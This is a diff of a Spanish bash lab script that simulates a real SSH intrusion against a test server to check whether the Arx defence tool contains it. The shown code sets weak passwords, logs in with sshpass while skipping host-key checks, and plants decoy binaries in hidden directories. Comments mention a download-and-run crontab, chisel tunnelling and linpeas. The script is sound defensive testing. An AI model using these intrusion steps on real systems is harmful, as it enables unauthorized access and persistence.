@@ -1,13 +1,13 @@
 #!/usr/bin/env bash
-# La intrusión del señuelo HTV-FS01 (8 de diciembre, B83), reproducida contra un servidor con Arx en --enforce, sin
+# Una intrusión real (B83), reproducida contra un servidor con Arx en --enforce, sin
 # nadie que conteste: el bot entró por SSH con contraseña en «test», dejó su programa en /var/tmp/.update-logs y un
-# crontab que baja y ejecuta código cada 30 min. Arx 0.0.9.2 lo vio todo por separado y esperó a una persona: corrió 19 h.
+# crontab que baja y ejecuta código cada 30 min. Arx 0.0.9.2 lo vio todo por separado y esperó a una persona.
 # Aquí Arx tiene que contenerlo solo, en menos de PLAZO segundos: la cuenta bloqueada, sus procesos terminados (con su
 # programa como evidencia), el crontab a la cuarentena, la IP de origen bloqueada y un incidente crítico que diga cómo
 # deshacerlo. Después, dos herramientas de intruso desde otra cuenta normal: un túnel con los argumentos de chisel
 # (binario renombrado) y un kit de escalada (linpeas).
 #
-# Dos servidores de pruebas (p. ej. VPS de Hetzner): la VÍCTIMA, limpia, y un ATACANTE con otra IP pública que pueda
+# Dos servidores de pruebas (p. ej. dos VPS en la nube): la VÍCTIMA, limpia, y un ATACANTE con otra IP pública que pueda
 # entrar por SSH a la víctima (si el atacante fuera tu máquina, Arx bloquearía tu IP: por eso otro servidor).
 #   ARX_VICTIM="-F cfg victima" ARX_ATTACKER="-F cfg atacante" ARX_PACKAGE=dist/arx_0.1.0~rc5_all.deb \
 #     bash lab/intrusion-lab.sh  < palabra
@@ -19,8 +19,8 @@ cd "$(dirname "$0")/.."
 : "${ARX_VICTIM:?ARX_VICTIM=\"opciones ssh destino\" (la víctima, como root)}"
 : "${ARX_ATTACKER:?ARX_ATTACKER=\"opciones ssh destino\" (el atacante, como root)}"
 PLAZO=${ARX_INTRUSION_DEADLINE:-120}
-# ARX_INTRUSION_PREEXISTING=1: el caso del señuelo tras actualizar (9-dic): la intrusión ocurre con Arx PARADO (rc4 en el
-# señuelo no la erradicó) y Arx arranca después; tiene que erradicar lo que ya estaba
+# ARX_INTRUSION_PREEXISTING=1: la infección ya estaba al actualizar: la intrusión ocurre con Arx PARADO y Arx arranca
+# después; tiene que erradicar lo que ya estaba
 PREEXISTING=${ARX_INTRUSION_PREEXISTING:-0}
 # ARX_INTRUSION_LEARNING=1: el minuto cero (rc7, punto 4 de Mauricio): Arx recién instalado con «¿Empezar a proteger ya?»,
 # SIN sellar y SIN --enforce, aprendiendo. El ataque llega mientras aprende: se contiene igual, y nada suyo se aprende
@@ -39,7 +39,7 @@ ATTACKER_IP=$(a "curl -s4 --max-time 10 https://api.ipify.org || hostname -I | c
 echo "▸ víctima $VICTIM_IP · atacante $ATTACKER_IP"
 [ -n "$VICTIM_IP" ] && [ -n "$ATTACKER_IP" ] && [ "$VICTIM_IP" != "$ATTACKER_IP" ] || { echo "IPs no válidas"; exit 2; }
 
-echo "▸ 1. la víctima: dos cuentas normales con contraseña débil y SSH con contraseña (como el señuelo), ANTES de sellar"
+echo "▸ 1. la víctima: dos cuentas normales con contraseña débil y SSH con contraseña (como en la intrusión real), ANTES de sellar"
 v "id test >/dev/null 2>&1 || useradd -m -s /bin/bash test; echo test:test123 | chpasswd
    id bob >/dev/null 2>&1 || useradd -m -s /bin/bash bob; echo bob:bob12345 | chpasswd
    id carol >/dev/null 2>&1 || useradd -m -s /bin/bash carol; echo carol:carol123 | chpasswd
@@ -92,16 +92,16 @@ if [ "$LEARNING" = 1 ]; then
     check "el servicio corre sin --enforce" "! grep -q -- '--enforce' /etc/systemd/system/arx.service"
 fi
 
-echo "▸ 3. el ataque del señuelo desde $ATTACKER_IP: contraseña, programa oculto en /var/tmp y crontab que baja y ejecuta"
+echo "▸ 3. el ataque desde $ATTACKER_IP: contraseña, programa oculto en /var/tmp y crontab que baja y ejecuta"
 a "command -v sshpass >/dev/null || { apt-get update -qq >/dev/null 2>&1; \
    DEBIAN_FRONTEND=noninteractive apt-get install -y -qq sshpass >/dev/null 2>&1; }"
 if [ "$PREEXISTING" = 1 ]; then
-    v "systemctl stop arx"   # como el señuelo con rc4: la infección ya estaba cuando llega la versión nueva
+    v "systemctl stop arx"   # la infección ya estaba cuando llega la versión nueva
     echo "  (Arx parado: la infección ocurre sin él)"
 fi
 T0=$(date +%s)
 # el C2 es el propio atacante, en su puerto 22 (el único que su cortafuegos de laboratorio deja): lo que se mide es que
-# la conexión salga, quede registrada por cuenta y se corte. gogu, como en el señuelo, se deja sin ejecutar
+# la conexión salga, quede registrada por cuenta y se corte. gogu, como en la intrusión real, se deja sin ejecutar
 a "sshpass -p test123 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o PubkeyAuthentication=no \
      test@$VICTIM_IP 'mkdir -p /var/tmp/.update-logs && cp /bin/sleep /var/tmp/.update-logs/Update && cp /bin/sleep /tmp/cache
        cp /bin/sleep /dev/shm/gogu
